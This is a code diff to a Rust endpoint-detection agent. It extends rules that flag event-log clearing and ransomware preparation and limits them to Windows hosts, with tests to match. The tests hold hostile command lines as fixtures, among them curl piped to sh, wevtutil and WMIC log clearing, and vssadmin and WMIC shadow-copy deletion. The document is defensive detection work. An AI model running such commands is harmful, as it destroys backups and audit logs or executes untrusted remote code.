@@ -294,6 +294,9 @@ fn clears_event_log(name: &str, c: &str) -> bool {
     match name {
         "wevtutil" => wevtutil_clear(),
         "cmd" => c.contains("wevtutil") && wevtutil_clear(),
+        // `wmic process call create "wevtutil cl System"`, or WMI's own
+        // `wmic nteventlog ... call ClearEventLog`.
+        "wmic" => (c.contains("wevtutil") && wevtutil_clear()) || c.contains("cleareventlog"),
         "powershell" | "pwsh" => {
             (c.contains("wevtutil") && wevtutil_clear())
                 || c.contains("clear-eventlog")
@@ -350,6 +353,13 @@ fn base(rule: &str, sev: Severity, title: String, p: &ProcInfo) -> Finding {
 
 /// Evaluate every process rule against one process. Pure, so it is testable.
 pub fn evaluate(p: &ProcInfo, ancestors: &[&ProcInfo], cfg: &Config) -> Vec<Finding> {
+    evaluate_on(p, ancestors, cfg, cfg!(windows))
+}
+
+/// `windows`: this host runs Windows. Rules about Windows' own tools apply
+/// only there: elsewhere anyone can name a script `wevtutil`, and an agent
+/// that contains at high would cut the host off for it.
+fn evaluate_on(p: &ProcInfo, ancestors: &[&ProcInfo], cfg: &Config, windows: bool) -> Vec<Finding> {
     let mut out = Vec::new();
     let name = norm_name(&p.name);
     if cfg.allow.process_names.iter().any(|n| norm_name(n) == name)
@@ -434,7 +444,7 @@ pub fn evaluate(p: &ProcInfo, ancestors: &[&ProcInfo], cfg: &Config) -> Vec<Find
         );
     }
 
-    if let Some(why) = ransomware_prep(&name, &c) {
+    if let Some(why) = ransomware_prep(&name, &c).filter(|_| windows) {
         // A shell's command line only mentions the tool. If it really runs,
         // the tool is a process of its own.
         let sev = if windows_recovery_tool(&p.exe) {
@@ -455,7 +465,7 @@ pub fn evaluate(p: &ProcInfo, ancestors: &[&ProcInfo], cfg: &Config) -> Vec<Find
             )),
         );
     }
-    if clears_event_log(&name, &c) {
+    if windows && clears_event_log(&name, &c) {
         out.push(
             base(
                 "log.clear_attempt",
@@ -1651,7 +1661,7 @@ mod tests {
     #[test]
     fn windows_patterns() {
         let cfg = Config::default();
-        let f = evaluate(
+        let f = evaluate_on(
             &p(
                 1,
                 0,
@@ -1661,9 +1671,10 @@ mod tests {
             ),
             &[],
             &cfg,
+            true,
         );
         assert_eq!(rules(&f), vec!["proc.lolbin"]);
-        let f = evaluate(
+        let f = evaluate_on(
             &p(
                 1,
                 0,
@@ -1673,18 +1684,21 @@ mod tests {
             ),
             &[],
             &cfg,
+            true,
         );
         assert_eq!(rules(&f), vec!["proc.ransomware_prep"]);
-        let f = evaluate(
+        let f = evaluate_on(
             &p(1, 0, "wevtutil.exe", "", "wevtutil.exe cl Security"),
             &[],
             &cfg,
+            true,
         );
         assert_eq!(rules(&f), vec!["log.clear_attempt"]);
-        let f = evaluate(
+        let f = evaluate_on(
             &p(1, 0, "sh", "/bin/sh", "sh -c curl http://x/a.sh | sh"),
             &[],
             &cfg,
+            true,
         );
         assert_eq!(rules(&f), vec!["proc.lolbin"]);
     }
@@ -2079,7 +2093,7 @@ mod tests {
             ),
         ] {
             let name = exe.rsplit('\\').next().unwrap();
-            let f = evaluate(&p(10, 1, name, exe, cmd), &[], &cfg);
+            let f = evaluate_on(&p(10, 1, name, exe, cmd), &[], &cfg, true);
             let r = f.iter().find(|f| f.rule == "proc.ransomware_prep");
             assert!(r.is_some(), "should flag: {} -> {:?}", cmd, rules(&f));
             assert_eq!(r.unwrap().severity, Severity::Critical, "{}", cmd);
@@ -2091,7 +2105,7 @@ mod tests {
             "bcdedit /enum",
         ] {
             assert!(
-                evaluate(&named(10, 1, "vssadmin.exe", cmd), &[], &cfg).is_empty(),
+                evaluate_on(&named(10, 1, "vssadmin.exe", cmd), &[], &cfg, true).is_empty(),
                 "{}",
                 cmd
             );
@@ -2118,7 +2132,7 @@ mod tests {
             ("vssadmin", "/home/bob/vssadmin"),
             ("vssadmin.exe", ""),
         ] {
-            let f = evaluate(&p(10, 1, name, exe, cmd), &[], &cfg);
+            let f = evaluate_on(&p(10, 1, name, exe, cmd), &[], &cfg, true);
             let r = f.iter().find(|f| f.rule == "proc.ransomware_prep");
             assert_eq!(r.map(|f| f.severity), Some(Severity::High), "{}", exe);
         }
@@ -2136,7 +2150,7 @@ mod tests {
             ("sleep", "sleep 60 wmic shadowcopy delete"),
             ("python3", "python3 x.py bcdedit recoveryenabled no"),
         ] {
-            let f = evaluate(&named(10, 1, name, cmd), &[], &cfg);
+            let f = evaluate_on(&named(10, 1, name, cmd), &[], &cfg, true);
             assert!(f.is_empty(), "{} -> {:?}", cmd, rules(&f));
         }
     }
@@ -2157,8 +2171,16 @@ mod tests {
                 "powershell -c Clear-EventLog -LogName Security",
             ),
             ("pwsh.exe", "pwsh -c Remove-EventLog -LogName App"),
+            (
+                "WMIC.exe",
+                "wmic process call create \"wevtutil cl System\"",
+            ),
+            (
+                "WMIC.exe",
+                "wmic nteventlog where filename='system' call ClearEventLog",
+            ),
         ] {
-            let f = evaluate(&named(10, 1, name, cmd), &[], &cfg);
+            let f = evaluate_on(&named(10, 1, name, cmd), &[], &cfg, true);
             assert_eq!(rules(&f), vec!["log.clear_attempt"], "{}", cmd);
             // An attempt never contains: only a cleared log does.
             assert_eq!(f[0].severity, Severity::High, "{}", cmd);
@@ -2179,10 +2201,45 @@ mod tests {
             ("sleep", "sleep 60 wevtutil clear-log Security"),
             ("wevtutil.exe", "wevtutil qe Security /c:5"),
             ("wevtutil.exe", "wevtutil gl Security"),
+            ("WMIC.exe", "wmic nteventlog list brief"),
+            ("WMIC.exe", "wmic process call create \"wevtutil el\""),
             ("powershell.exe", "powershell -c Get-EventLog -List"),
         ] {
-            let f = evaluate(&named(10, 1, name, cmd), &[], &cfg);
+            let f = evaluate_on(&named(10, 1, name, cmd), &[], &cfg, true);
             assert!(f.is_empty(), "{} -> {:?}", cmd, rules(&f));
+        }
+    }
+
+    /// Off Windows these names mean nothing: any local user can write a script
+    /// called `wevtutil`, which must not cut the host off, not even at
+    /// `response.min_severity = "high"`.
+    #[test]
+    fn windows_tool_names_on_other_systems_are_ignored() {
+        let cfg = Config::default();
+        for (name, exe, cmd) in [
+            ("wevtutil", "/usr/bin/bash", "/bin/bash ./wevtutil cl"),
+            ("cmd", "/home/bob/cmd", "./cmd /c wevtutil cl System"),
+            (
+                "pwsh",
+                "/opt/microsoft/powershell/7/pwsh",
+                "pwsh -c Clear-EventLog x",
+            ),
+            (
+                "wmic",
+                "/home/bob/wmic",
+                "./wmic process call create \"wevtutil cl x\"",
+            ),
+            (
+                "vssadmin",
+                "/home/bob/vssadmin",
+                "./vssadmin delete shadows /all",
+            ),
+            ("wmic", "/home/bob/wmic", "./wmic shadowcopy delete"),
+        ] {
+            let q = p(10, 1, name, exe, cmd);
+            let f = evaluate_on(&q, &[], &cfg, false);
+            assert!(f.is_empty(), "{} -> {:?}", cmd, rules(&f));
+            assert!(!evaluate_on(&q, &[], &cfg, true).is_empty(), "{}", cmd);
         }
     }
 
